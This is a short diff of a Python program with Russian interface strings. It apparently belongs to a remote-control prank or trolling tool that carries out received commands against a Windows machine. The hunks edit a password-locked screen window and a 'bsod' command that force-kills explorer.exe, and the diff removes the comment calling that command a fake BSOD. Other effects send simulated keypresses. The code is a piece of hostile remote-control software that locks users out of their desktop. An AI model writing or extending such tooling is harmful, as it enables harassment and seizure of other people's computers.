@@ -106,8 +106,8 @@ def show_locker(password, text):
         def check_pwd(event=None):
             if pwd_entry.get() == password:
                 _locker_window.destroy()
-                global _locker_window
-                _locker_window = None
+                globals()['_locker_window'] = None
+        
         pwd_entry.bind("<Return>", check_pwd)
         tk.Button(_locker_window, text="Разблокировать", command=check_pwd, bg="#333", fg="white").pack(pady=10)
     
@@ -225,7 +225,6 @@ def handle_command(cmd):
     
     # ЭФФЕКТЫ
     elif name == "bsod":
-        # Фейковый BSOD (просто закрывает explorer)
         subprocess.Popen("taskkill /f /im explorer.exe", shell=True)
     elif name == "effect_flip" or name == "flip":
         ctypes.windll.user32.keybd_event(0x12, 0, 0, 0)
